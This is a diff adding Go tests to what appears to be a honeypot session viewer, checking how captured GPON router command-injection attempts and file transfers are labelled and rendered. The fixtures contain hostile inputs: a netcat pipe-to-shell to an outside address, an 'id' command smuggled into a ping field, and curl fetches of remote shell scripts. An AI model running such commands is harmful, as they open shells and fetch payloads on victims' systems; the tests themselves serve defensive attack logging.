@@ -73,3 +73,99 @@ func TestHTTPRequestEvidenceLabelsNemesIIS(t *testing.T) {
 		t.Errorf("request = %+v", blocks[0].Request)
 	}
 }
+
+func TestHTTPRequestEvidenceLabelsBoaForms(t *testing.T) {
+	sysCmd := &store.Session{
+		AuthMethod: "http/netlink-gpon-rce",
+		Events: []ingest.Event{
+			{Kind: "http", LoginSID: "one", Input: "POST /boaform/adminformLogout//boaform/admin/formSysCmd"},
+			{Kind: "cmd", LoginSID: "one", Input: "nc 185.221.64.112 4545|sh"},
+			{Kind: "xfer", LoginSID: "one", Output: `tool=nc target="185.221.64.112:4545" rx=0 tx=0 duration_ms=10002 status="connection timed out"`},
+			{Kind: "http-response", LoginSID: "one", Output: "status=302 body_bytes=0 streamed=false"},
+		},
+	}
+	blocks := transcriptBlocks(sysCmd)
+	if len(blocks) != 1 || blocks[0].Request == nil || blocks[0].Term == nil {
+		t.Fatalf("blocks = %+v", blocks)
+	}
+	if blocks[0].Request.CVE != "" || blocks[0].Request.Name != "Netlink GPON formSysCmd command injection" {
+		t.Errorf("formSysCmd request = %+v, want empty CVE and formSysCmd name", blocks[0].Request)
+	}
+	if len(blocks[0].Term.Lines) != 2 || blocks[0].Term.Lines[1].Kind != "note" ||
+		blocks[0].Term.Lines[1].Text != "[nc 185.221.64.112:4545 — 0 B transferred · connection timed out (10s)]" {
+		t.Errorf("formSysCmd terminal lines = %+v", blocks[0].Term.Lines)
+	}
+
+	ping := &store.Session{
+		AuthMethod: "http/netlink-gpon-rce",
+		Events: []ingest.Event{
+			{Kind: "http", LoginSID: "two", Input: "POST /boaform/admin/formPing"},
+			{Kind: "cmd", LoginSID: "two", Input: "ping -c 4 127.0.0.1; id"},
+		},
+	}
+	pingBlocks := transcriptBlocks(ping)
+	if len(pingBlocks) != 1 || pingBlocks[0].Request == nil ||
+		pingBlocks[0].Request.CVE != "CVE-2020-8958" || pingBlocks[0].Request.Name != "GPON diagnostics injection" {
+		t.Errorf("formPing blocks = %+v", pingBlocks)
+	}
+}
+
+func TestXferRenderingAcrossToolsAndCardFallback(t *testing.T) {
+	cases := []struct {
+		raw  string
+		want string
+	}{
+		{
+			raw:  `tool=nc target="185.221.64.112:4545" rx=1536 tx=84 duration_ms=420`,
+			want: "nc 185.221.64.112:4545 — 1.5 KB received, 84 B sent (400ms)",
+		},
+		{
+			raw:  `tool=scp target="/tmp/bot" rx=4096 tx=0 duration_ms=50`,
+			want: "scp /tmp/bot — 4.0 KB received",
+		},
+		{
+			raw:  `tool=sftp rx=0 tx=0 duration_ms=250`,
+			want: "sftp — 0 B transferred (300ms)",
+		},
+		{
+			raw:  `tool=curl target="http://1.2.3.4/x.sh" rx=2048 tx=0 duration_ms=310 status="200 OK"`,
+			want: "curl http://1.2.3.4/x.sh — 200 OK · 2.0 KB received (300ms)",
+		},
+	}
+	for _, tc := range cases {
+		if got := formatXferNote(tc.raw); got != tc.want {
+			t.Errorf("formatXferNote(%q) = %q, want %q", tc.raw, got, tc.want)
+		}
+	}
+
+	// Out-of-band transfer on an HTTP request with no shell command renders on the HTTP card.
+	noShell := &store.Session{
+		AuthMethod: "http/nextjs-action",
+		Events: []ingest.Event{
+			{Kind: "http", LoginSID: "one", Input: "POST /"},
+			{Kind: "xfer", LoginSID: "one", Output: `tool=url-fetch target="http://1.2.3.4/drop.sh" rx=0 tx=0 duration_ms=2000 status="connection refused"`},
+		},
+	}
+	blocks := transcriptBlocks(noShell)
+	if len(blocks) != 1 || blocks[0].Request == nil || blocks[0].Term != nil || len(blocks[0].Request.Actions) != 1 {
+		t.Fatalf("no-shell blocks = %+v", blocks)
+	}
+	act := blocks[0].Request.Actions[0]
+	if act.Label != "Transfer" || act.Code != "http://1.2.3.4/drop.sh" || !strings.Contains(act.Detail, "connection refused") {
+		t.Errorf("action = %+v", act)
+	}
+
+	// Legacy SCP/SFTP sessions without xfer events fall back to session RX/TX bytes.
+	legacySFTP := &store.Session{
+		Env:     "opensuse-leap",
+		OS:      "openSUSE Leap 15.6 x86_64",
+		User:    "root",
+		RXBytes: 2048,
+		TXBytes: 512,
+		Events:  []ingest.Event{{Kind: "sftp", Input: "sftp"}},
+	}
+	term := transcriptTerm(legacySFTP)
+	if len(term.Lines) != 2 || term.Lines[1].Kind != "note" || term.Lines[1].Text != "[sftp — 2.0 KB received, 512 B sent]" {
+		t.Errorf("legacy sftp lines = %+v", term.Lines)
+	}
+}
